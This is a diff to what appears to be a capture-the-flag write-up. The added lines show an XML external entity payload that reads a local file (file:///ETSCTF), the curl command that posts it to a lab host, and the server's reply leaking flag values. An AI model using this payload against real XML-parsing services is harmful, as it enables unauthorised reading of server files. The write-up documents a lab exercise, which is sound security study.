@@ -124,3 +124,19 @@ Perform the login test with curl eg.
 
 -- $ curl -s -d @credential.xml http://10.0.1.1/5thGrade/
 You have logged in as user admin with password admin ETSCTF_1d560a80973f231715b061726264ce25[ble: EOF]  
+
+
+--------------------------------------------------------------
+# Then I saw the 1stGrade ETSCTF FILE using this payload:
+<?xml version="1.0"?>
+<!DOCTYPE test [
+    <!ENTITY xxe SYSTEM "file:///ETSCTF">
+]>
+<creds>
+    <user>&xxe;</user>
+    <pass>admin</pass>
+</creds>
+
+$ curl -s -d @lfi.xml http://10.0.1.1/1stGrade/
+You have logged in as user ETSCTF_fd591191e15642093f8f20c0a3fa5b03
+ with password admin ETSCTF_4f919b4de0f18c6626d20f68972b6540[ble: EOF]     
